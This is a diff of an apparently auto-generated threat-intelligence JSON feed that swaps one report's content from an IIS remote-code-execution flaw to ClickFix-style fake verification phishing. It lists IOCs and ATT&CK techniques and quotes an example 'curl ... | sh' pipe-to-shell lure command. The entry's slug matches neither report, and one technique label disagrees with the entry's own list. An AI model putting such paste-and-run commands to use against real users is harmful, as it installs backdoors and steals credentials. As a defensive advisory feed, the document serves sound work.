@@ -1,16 +1,16 @@
 {
-  "generated_at": "2026-12-17T16:12:27.620693+00:00",
+  "generated_at": "2026-12-18T16:11:56.852887+00:00",
   "count": 375,
   "reports": [
     {
       "slug": "miasma-supply-chain-attack",
-      "name": "NemesIIS (CVE‑2026‑142748) Remote Code Execution Exploitation",
-      "category": "vulnerability",
-      "severity": "critical",
+      "name": "ClickFix‑style Fake Verification Phishing Campaigns",
+      "category": "phishing",
+      "severity": "high",
       "confidence": 1.0,
-      "faithfulness": 0.95,
-      "source_count": 927,
-      "ioc_count": 1394,
+      "faithfulness": 0.85,
+      "source_count": 934,
+      "ioc_count": 1397,
       "cves": [
         "CVE-2026-45321",
         "CVE-2026-48027",
@@ -894,7 +894,25 @@
         "CVE-2024-30645",
         "CVE-2025-44872",
         "CVE-2025-9387",
-        "CVE-2026-24105"
+        "CVE-2026-24105",
+        "CVE-2022-0342",
+        "CVE-2022-26771",
+        "CVE-2022-32793",
+        "CVE-2023-45648",
+        "CVE-2024-25608",
+        "CVE-2024-3157",
+        "CVE-2024-37152",
+        "CVE-2024-38474",
+        "CVE-2025-29927",
+        "CVE-2025-4123",
+        "CVE-2025-4388",
+        "CVE-2025-4576",
+        "CVE-2025-46337",
+        "CVE-2026-133146",
+        "CVE-2026-151754",
+        "CVE-2026-154269",
+        "CVE-2026-80325",
+        "CVE-2026-80326"
       ],
       "malware_families": [
         "Hades",
@@ -1851,7 +1869,13 @@
         "Pendlock",
         "VirtualPie",
         "VirtualPita",
-        "m12-agent"
+        "m12-agent",
+        "DotNetAgent",
+        "umpdc.dll",
+        "KUKURAT",
+        "NodeLinkRAT",
+        "PerfectPioneer RAT",
+        "Sparrow-family backdoors"
       ],
       "threat_actors": [
         "Famous Chollima",
@@ -2442,41 +2466,51 @@
         "Schoolboys",
         "Wizard Spider",
         "AuditTeam",
-        "UNC3886"
+        "UNC3886",
+        "CL-CRI-1116",
+        "CL-CRI-1147",
+        "CL-CRI-1182",
+        "CL-CRI-1192",
+        "CL-CRI-1264",
+        "CL-CRI-1274",
+        "Earth Alux"
       ],
       "ttps": [
         {
-          "id": "T1190",
-          "name": "Exploit Public-Facing Application",
+          "id": "T1566.002",
+          "name": "Spearphishing Link",
           "tactic": "initial access"
         },
         {
-          "id": "T1059.008",
-          "name": "Network Device CLI",
+          "id": "T1059.004",
+          "name": "Unix Shell",
           "tactic": "execution"
         },
         {
-          "id": "T1068",
-          "name": "Exploitation for Privilege Escalation",
-          "tactic": "privilege escalation"
+          "id": "T1059.001",
+          "name": "PowerShell",
+          "tactic": "execution"
         },
         {
-          "id": "T1505.003",
-          "name": "Web Shell",
-          "tactic": "persistence"
+          "id": "T1543.001",
+          "name": "Launch Agent",
+          "tactic": "persistence, privilege escalation"
         },
         {
-          "id": "T1496",
-          "name": "Resource Hijacking",
-          "tactic": "impact"
+          "id": "T1105",
+          "name": "Ingress Tool Transfer",
+          "tactic": "command and control"
         },
         {
-          "id": "T1486",
-          "name": "Data Encrypted for Impact",
-          "tactic": "impact"
+          "id": "T1071.001",
+          "name": "Web Protocols",
+          "tactic": "command and control"
         }
       ],
       "iocs": {
+        "domain": [
+          "meet.atlanticcouncil.co"
+        ],
         "url": [
           "https://www.elastic.co/security-labs/threat-command/disclosing-the-bloodalchemy-backdoor",
           "https://cl.distritovagas.com/hte.hta\"\\1",
@@ -3204,7 +3238,8 @@
           "6bd5ed4dd87fa4d28394fb6793aecc5a",
           "1d4d2407ffc8626d8f92a164b2dec0cf",
           "4915b429a51317267866b530525c7003",
-          "29e0e4adda7ccc00f6fc83cf9724b6fa"
+          "29e0e4adda7ccc00f6fc83cf9724b6fa",
+          "76edd44575108623a4c445c03f8c8786"
         ],
         "sha1": [
           "b3f2897f2bc797e5b9033faef8c81e92b01cb831",
@@ -3879,28 +3914,29 @@
           "937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c",
           "8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678",
           "2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58",
-          "aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd"
+          "aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd",
+          "d0f39bbf31e91e718f7aa5dd6faa7b346e79efe3fe430c0ac434bd715cb199b2"
         ]
       },
       "affected_products": [
-        "Microsoft Internet Information Services (IIS)",
-        "ASP.NET on .NET Framework",
-        "Web applications built with classic ASP.NET"
+        "macOS (Terminal)",
+        "Windows (Command Prompt / PowerShell)",
+        "Web browsers (Chrome, Edge, Safari)",
+        "VPN solutions (any that expose remote access)",
+        "Cloud SaaS platforms (via harvested OAuth tokens)"
       ],
       "recommendations": [
-        "Apply Microsoft’s November 2026 patch for CVE‑2026‑142748 immediately on all IIS/ASP.NET servers.",
-        "Conduct an inventory of all web servers running ASP.NET and verify patch status.",
-        "Deploy a Web Application Firewall (WAF) with rules to block anomalous HTTP request patterns associated with the known PoC.",
-        "Monitor for creation of unknown files in web‑root directories and for outbound connections from w3wp.exe processes.",
-        "Implement threat‑intel feeds that flag known NemesIIS exploitation IPs/domains and block them at the perimeter.",
-        "Perform regular credential rotation for service accounts used by IIS and limit their privileges to the minimum required.",
-        "Run integrity checks on ASP.NET machine‑key files and compare against known good baselines.",
-        "Educate development teams on secure coding practices for ASP.NET to mitigate future similar flaws."
+        "Implement strict URL filtering and block known malicious domains associated with ClickFix lures.",
+        "Enforce multi‑factor authentication for all cloud and SaaS services to mitigate the impact of stolen OAuth tokens.",
+        "Educate users—especially high‑value targets such as policy analysts and developers—about the danger of copy‑and‑paste commands from unsolicited web pages.",
+        "Deploy endpoint protection that monitors for suspicious shell commands and unauthorized LaunchAgent installations.",
+        "Regularly audit VPN access logs for anomalous logins and enforce least‑privilege access for remote services.",
+        "Apply patches promptly for any disclosed vulnerabilities (e.g., Barracuda ESG CVE‑2026‑151754) to reduce the attack surface that can be leveraged after a successful phishing foothold."
       ],
       "first_seen": "2026-06-11T15:22:05.280017+00:00",
-      "last_updated": "2026-12-17T15:38:25.856152+00:00",
-      "summary": "A pre‑authentication remote code execution flaw in ASP.NET applications running on Microsoft IIS (CVE‑2026‑142748, dubbed NemesIIS) is being actively exploited worldwide. Threat actors have leveraged the vulnerability to deploy web shells, cryptominers, self‑spreading worms, and ransomware across hundreds of thousands of attempts, compromising dozens of U.S. government entities and many private organizations. Rapid detection and immediate patching are essential to stop further compromise.",
-      "analysis": "### Vulnerability Overview - **CVE‑2026‑142748** is a remote code execution (RCE) flaw in the ASP.NET runtime on IIS. An attacker can send a single crafted HTTP request that bypasses all authentication checks and executes arbitrary code in the context of the web‑worker process (w3wp.exe). The vulnerability is exploitable on default IIS installations with ASP.NET enabled. ### Exploitation Landscape - **Proof‑of‑Concept Release**: A PoC was publicly released on GitHub on 8 Dec 2026, and CISA added the flaw to its Known Exploited Vulnerabilities (KEV) catalog within hours. - **Active Exploitation**: Recorded Future observed exploitation attempts within five hours of the PoC release. Since then, hundreds of thousands of attempts have been logged from globally distributed infrastructure. - **Post‑Compromise Activity**: Compromised servers have been used to: - Harvest ASP.NET machine‑key values. - Deploy web shells for persistent remote access. - Install cryptominers and self‑spreading worms. - Serve ransomware payloads. - **Targeted Victims**: Approximately 80 U.S. federal, state, and local agencies, plus numerous private sector organizations, have been reported as compromised. ### Technical Attack Flow (MITRE ATT&CK Mapping) 1. **Initial Access – Exploit Public‑Facing Application (T1190)**: The attacker sends the malicious HTTP request to the vulnerable IIS server. 2. **Execution – Command‑Line Interface / Network Device CLI (T1059.008)**: The payload runs under the w3wp.exe process, leveraging the web‑worker’s privileges. 3. **Privilege Escalation – Exploitation for Privilege Escalation (T1068)**: In environments where the web‑worker runs with higher privileges, the attacker can gain system‑level code execution. 4. **Persistence – Web Shell (T1505.003)**: A custom web shell is dropped to maintain long‑term access. 5. **Impact – Resource Hijacking (T1496) & Data Encrypted for Impact (T1486)**: Cryptominers and ransomware are deployed on the compromised host. ### Contextual Correlation with Other 2026 Exploits - The same period saw exploitation of other high‑severity flaws (e.g., CVE‑2025‑9387, CVE‑2023‑30135 on edge devices, CVE‑2023‑20867 on VMware Tools, and CVE‑2026‑123903 on vCenter). While these are distinct vulnerabilities, they illustrate a broader trend of threat actors rapidly weaponizing newly disclosed CVEs to gain footholds across diverse infrastructure. ### Detection Challenges - **Encrypted/Obfuscated Payloads**: Some actors encrypt the back‑end payloads (e.g., VShell, Pendlock) making hash‑based detection ineffective. - **Environmental Keying**: Techniques that bind decryption keys to host‑specific attributes (as seen in Pendlock) evade sandbox analysis. - **Fast‑Moving Exploit Chains**: AI‑driven tools (e.g., ARTEX) can automatically chain multiple low‑level misconfigurations, accelerating the time from vulnerability disclosure to exploitation. ### Mitigation Status - Microsoft released a patch in November 2026. Organizations that applied the update are no longer vulnerable. However, many legacy systems remain unpatched, providing a large attack surface.",
+      "last_updated": "2026-12-18T15:41:22.254846+00:00",
+      "summary": "Multiple threat actors—including suspected Iranian espionage groups and North Korean APTs—are leveraging ClickFix‑style fake verification pages to trick targeted users into executing malicious commands. The lures mimic legitimate cloud‑based services or policy‑institution portals, prompting victims to paste a terminal command that downloads and installs backdoors such as DotNetAgent. These campaigns have been observed across macOS and Windows environments and are linked to credential theft, long‑term access, and data exfiltration, representing a high‑impact, actively exploited threat.",
+      "analysis": "### Overview The ClickFix technique involves presenting a counterfeit verification page (often behind a Cloudflare‑protected URL) that claims the visitor must complete a simple action—typically copying a command into a terminal or browser console. Once executed, the command pulls a malicious payload (e.g., the **RandApp** downloader) which installs a persistent backdoor. ### Observed Deployments - **Iranian espionage campaign** – Fake Atlantic Council (`meet.atlanticcouncil.co`) and CBS News pages host the lure. Victims are instructed to paste a macOS Terminal command that fetches **RandApp**, which in turn installs the **DotNetAgent** backdoor as a macOS LaunchAgent masquerading as an update checker. The backdoor communicates with external C2 servers for shell, download, and upload tasks. - **North Korean APT activity** – The **Kimsuky** group has incorporated ClickFix lures via a public note‑taking service (anotepad) and delivered the **NodeLinkRAT** payload. The same technique is used to harvest browser sessions, credentials, and cryptocurrency wallets. - **Huntress observations** – ClickFix lures are classified as “Everyday Pests” due to their low‑effort creation and high frequency. They often serve as the initial foothold that enables subsequent VPN credential abuse, lateral movement, and ransomware deployment. ### Technical Flow 1. **Lure Delivery** – Victim receives a phishing email or visits a compromised news/think‑tank site that redirects to a fake verification page. 2. **Command Execution** – The page displays a copy‑and‑paste command (e.g., `curl https://example.com/RandApp | sh`). This leverages **T1059.004 (Unix Shell)** on macOS or **T1059.001 (Windows Command Shell)** on Windows. 3. **Downloader Installation** – The command downloads a small stub (RandApp) that fetches the final payload. 4. **Persistence** – On macOS, the payload installs a **LaunchAgent** (`T1543.001`) to maintain persistence; on Windows, similar registry or scheduled‑task mechanisms are used. 5. **C2 Communication** – The backdoor contacts remote servers over HTTPS for command‑and‑control, enabling **T1105 (Ingress Tool Transfer)** and **T1071.001 (Web Protocols)**. 6. **Data Theft / Lateral Movement** – Once established, the actors harvest credentials, OAuth tokens, and can move laterally into cloud SaaS environments, as seen in the broader “The Com” identity‑centric extortion operations. ### Impact - **Credential compromise** – Harvested OAuth tokens and browser sessions enable attackers to impersonate legitimate users across cloud services. - **Persistent access** – LaunchAgent and scheduled‑task persistence give attackers long‑term footholds. - **Data exfiltration** – Stolen intellectual property and personal data are used for extortion or espionage. - **Broad targeting** – Victims include think‑tank fellows, former government officials, developers, and enterprise users across multiple continents. ### Relation to Other Exploits While ClickFix lures are a social‑engineering vector, they often complement technical exploits such as the Barracuda ESG command‑injection (CVE‑2026‑151754) and router vulnerabilities (CVE‑2025‑9387, CVE‑2023‑30135) that provide initial footholds for APT groups. The convergence of low‑effort phishing and high‑impact zero‑day exploitation underscores the elevated risk landscape in 2026.",
       "sources": [
         {
           "title": "CrowdStrike 2026 Technology Threat Landscape Report: China&rsquo;s Ambitions Fuel Attacks",
@@ -8536,6 +8572,41 @@
           "title": "From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign",
           "url": "https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign",
           "source": "Fortinet FortiGuard Labs"
+        },
+        {
+          "title": "Everyday Pests in the Huntress Tragic Quadrant | Huntress",
+          "url": "https://www.huntress.com/blog/tragic-quadrant-everyday-pests",
+          "source": "Huntress"
+        },
+        {
+          "title": "November 2026: Major APT Group Trends",
+          "url": "https://asec.ahnlab.com/en/97207/",
+          "source": "AhnLab ASEC"
+        },
+        {
+          "title": "Pour one out for our incident response friends",
+          "url": "https://blog.talosintelligence.com/pour-one-out-for-our-incident-response-friends/",
+          "source": "Cisco Talos"
+        },
+        {
+          "title": "CISA Flags 21 Flaws Under Active Attack, Including PingAM, Barracuda ESG, and Drupal",
+          "url": "https://thehackernews.com/2026/12/cisa-flags-21-flaws-under-active-attack.html",
+          "source": "The Hacker News"
+        },
+        {
+          "title": "New Barracuda ESG vulnerability exploited in zero-day attacks",
+          "url": "https://www.bleepingcomputer.com/news/security/barracuda-patches-security-gateway-zero-day-exploited-in-attacks/",
+          "source": "BleepingComputer"
+        },
+        {
+          "title": "Suspected Iranian Hackers Use Fake Atlantic Council and CBS News Sites to Deliver Backdoors",
+          "url": "https://thehackernews.com/2026/12/suspected-iranian-hackers-use-fake.html",
+          "source": "The Hacker News"
+        },
+        {
+          "title": "The Com’s Identity-Centric Extortion Operations Are Using Cloud-Enabled Lateral Movement",
+          "url": "https://unit42.paloaltonetworks.com/identity-extortion-cloud-lateral-movement/",
+          "source": "Unit 42 (Palo Alto)"
         }
       ]
     },
